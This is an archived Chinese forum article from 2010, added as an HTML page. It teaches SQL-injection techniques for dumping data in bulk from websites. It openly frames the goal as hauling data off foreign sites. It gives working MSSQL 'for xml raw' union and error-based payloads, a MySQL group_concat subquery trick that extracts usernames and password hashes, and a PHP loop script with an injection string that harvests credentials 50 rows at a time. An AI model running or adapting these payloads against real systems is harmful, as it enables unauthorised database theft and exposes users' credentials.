@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>SQL注入中获取数据的一些技巧</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>SQL注入中获取数据的一些技巧</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2010-04-28 14:36:19
+
+<br>
+
+浏览：3973
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">SQL注入中获取数据的一些技巧</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2010-04-28 14:36:19</span>
+<span class="meta_comments"><a href="articles-1345.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3973</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">最近接触了好多欧美日韩台数据库的数据搬运工，很多目标站想拿下来很难很难，不过大家看中的只是数据而非webshell，webshell只是为了搬运数据方便一点。于是试问下，只存在注入时，您还在一条条搬么？<br>
+<br>
+一、MSSQL获取数据：<br>
+<br>
+用的比较多的就是for xml raw了，MSSQL2000都支持的！<br>
+<br>
+注入中显示数据的两个办法均可以使用，一是union select、二是显错，以MSSQL2005为例：<div id="code0"><pre><code class="sql">select username from members where 1=2 union select top 3 username from members for xml raw</code></pre></div>返回（如果username重复，自动去除重复值）：<br>
+<br>
+<div class="quote"><blockquote>&lt;row username="admin"/&gt;&lt;row username="Anna"/&gt;&lt;row username="oldjun"/&gt;</blockquote></div><div id="code1"><pre><code class="sql">select username from members&nbsp;&nbsp;where 1=(select top 3 username from members for xml raw)</code></pre></div>返回：<br>
+<br>
+<div class="quote"><blockquote>Msg 245, Level 16, State 1, Line 1<br>
+Conversion failed when converting the nvarchar value '&lt;row username="admin"/&gt;&lt;row username="Anna"/&gt;&lt;row username="oldjun"/&gt;' to data type int.</blockquote></div><br>
+
+<br>
+当数据量很大，无webshell，有注入点可以利用的时候，for xml raw 是不错的获取批量数据的办法！为了不让返回的数据量过大，top可以限制小一点，比如100，另外要附加脚本或者程序对返回值进行处理。<br>
+<br>
+二、MYSQL获取数据：<br>
+<br>
+用的比较多的是group_concat，mysql&gt;=4.1支持该函数，可能很多人知道了，但我看过的文章几乎都是用来读table_name或者column_name的，毕竟表名、列名的数据量不大，所以用起来很方便，可以一下子把所有表名或者所有列名读出来。不过用group_concat批量注入读数据的很少，虽然可以提高效率，增快速度。<br>
+<br>
+因为group_concat有个瓶颈，当group_concat与limit连用时，limit不起作用（也许是先执行group_concat），于是group_concat一次性读出很多条数据（取决于group_concat_max_len，默认1024），而一般网站数据量都是很大的。一旦不能与limit连用，怎么获取之后的数据呢？<br>
+<br>
+其实简单变动下SQL语句即可以实现group_concat与limit连用：<div id="code2"><pre><code class="sql">select concat(group_concat(A.username separator 0x7c7c7c),0x3a,group_concat(A.password separator 0x7c7c7c)) from (select * from members limit 0,3) A</code></pre></div>返回：<br>
+<br>
+<div class="quote"><blockquote>guest|||admin|||oldjun:084e0343a0486ff05530df6c705c8bb4|||21232f297a57a5a743894a0e4a801fc3|||ad392a36c512176545900fd05772cbc6</blockquote></div><br>
+
+<br>
+于是简单做下字符串处理，前三条数据就出来了。为了返回不至于数据量过大，单次查询100以下一般可以接受的。<br>
+<br>
+三、给出部分示例代码（mysql group_concat 50条数据每次）：<div id="code3"><pre><code class="php">&lt;?<br>
+<br>
+if ($argc &lt; 3) {<br>
+&nbsp; &nbsp; print_r('<br>
++---------------------------------------------------------------------------+<br>
+Usage: php '.$argv[0].' start end(end: count/50)<br>
+Example:<br>
+php '.$argv[0].' 0 9999<br>
+Author:oldjun([url]http://www.oldjun.com[/url])<br>
++---------------------------------------------------------------------------+<br>
+');<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; error_reporting(7);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; ini_set('max_execution_time', 0);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; $start = $argv[1];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $over = $argv[2];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; for($i=$start;$i&lt;=$over;$i++){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; getdata($i);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+function getdata($i)<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $resp = send($i);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($resp){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; preg_match('#&lt;&lt;&lt;&lt;&lt;&lt;&lt;&lt;&lt;&lt;([^\n]+):([^\n]+)&gt;&gt;&gt;&gt;&gt;&gt;&gt;&gt;&gt;&gt;#', $resp, $value);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($value){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $namearr=explode("|||",$value[1]);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $passarr=explode("|||",$value[2]);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; for($j=0;$j&lt;50;$j++){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo $namearr[$j]."|||".$passarr[$j]."\r\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; unset($namearr);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; unset($passarr);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo $resp;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo "value error,return $i\r\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; getdata($i);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo "resp error,return $i\r\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&nbsp; &nbsp; &nbsp; &nbsp; getdata($i);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}<br>
+<br>
+function send($i)<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $limit=$i*50;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; //发送数据包代码省略<br>
+&nbsp; &nbsp; &nbsp; &nbsp; //注入语句示例：union select 1,2,3,4,CONCAT(0x3C3C3C3C3C3C3C3C3C3C,group_concat(A.username separator 0x7c7c7c),0x3a,group_concat(A.password separator 0x7c7c7c),0x3E3E3E3E3E3E3E3E3E3E) FROM (select * from members limit ".$limit.",50) A#<br>
+}<br>
+?&gt;</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
